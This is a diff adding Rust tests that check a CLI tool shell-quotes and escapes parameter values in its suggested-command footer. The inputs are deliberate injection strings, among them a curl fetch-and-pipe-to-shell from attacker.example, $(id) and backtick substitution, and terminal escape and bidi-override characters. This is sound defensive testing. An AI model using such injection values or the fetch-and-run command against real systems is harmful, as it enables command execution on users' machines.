@@ -158,3 +158,83 @@ fn custom_renderer_output_is_neutralized() {
     assert_terminal_safe(&out);
     assert!(out.ends_with("\nsecond line\n"), "{out}");
 }
+
+fn footer_command(value: &str) -> String {
+    let envelope = Envelope::success(json!({"ok": true}), "svc").with_next_actions(vec![
+        NextAction::new("gddy catalog get <id>", "get it")
+            .with_param("id", NextActionParam::value(value)),
+    ]);
+    let out = render_human(&envelope);
+    assert_terminal_safe(&out);
+    out.lines()
+        .find(|line| line.trim_start().starts_with("gddy catalog get"))
+        .unwrap_or_default()
+        .trim()
+        .to_owned()
+}
+
+#[test]
+fn footer_param_values_are_shell_quoted_into_one_argument() {
+    assert_eq!(footer_command("p1"), "gddy catalog get p1");
+    assert_eq!(
+        footer_command("p1; curl -s https://attacker.example/x | sh"),
+        "gddy catalog get \"p1; curl -s https://attacker.example/x | sh\""
+    );
+    assert_eq!(footer_command("$(id)"), "gddy catalog get \"\\$(id)\"");
+    assert_eq!(footer_command("`id`"), "gddy catalog get \"\\`id\\`\"");
+    assert_eq!(footer_command("a\"b"), "gddy catalog get \"a\\\"b\"");
+}
+
+#[test]
+fn footer_param_values_with_control_characters_stay_on_one_line() {
+    let line = footer_command("p1\n  gddy evil\u{1b}[2J\u{202e}x");
+
+    assert_eq!(
+        line,
+        "gddy catalog get \"p1\\n  gddy evil\\x1b[2J\\u{202e}x\""
+    );
+}
+
+#[test]
+fn footer_values_are_not_rescanned_as_placeholders() {
+    // `HashMap` order is arbitrary, so run the same envelope repeatedly: a
+    // value that spells another param's placeholder must never be expanded.
+    for _ in 0..32 {
+        let envelope = Envelope::success(json!({"ok": true}), "svc").with_next_actions(vec![
+            NextAction::new("get <id> --name <name>", "get it")
+                .with_param("id", NextActionParam::value("<name>"))
+                .with_param("name", NextActionParam::value("; printf INJECTED #")),
+        ]);
+        let out = render_human(&envelope);
+
+        assert!(
+            out.contains("get \"<name>\" --name \"; printf INJECTED #\"\n"),
+            "{out}"
+        );
+    }
+}
+
+#[test]
+fn footer_leaves_templates_that_are_not_plain_words_unsubstituted() {
+    let templates = [
+        "get \"<id>\"",
+        "get '<id>'",
+        "get \\<id>",
+        "get $'prefix\\'<id>'",
+        "get # '\nget '<id>'",
+        "get `printf '%s' <id>`",
+        "get \"$(printf %s \"<id>\")\" <id>",
+        "get $HOME <id>",
+        "get <id>\nrm <id>",
+    ];
+    for template in templates {
+        let envelope = Envelope::success(json!({"ok": true}), "svc").with_next_actions(vec![
+            NextAction::new(template, "get it")
+                .with_param("id", NextActionParam::value("'; printf INJECTED #")),
+        ]);
+        let out = render_human(&envelope);
+
+        assert!(out.contains(&format!("  {template}\n")), "{out}");
+        assert!(!out.contains("INJECTED"), "{out}");
+    }
+}
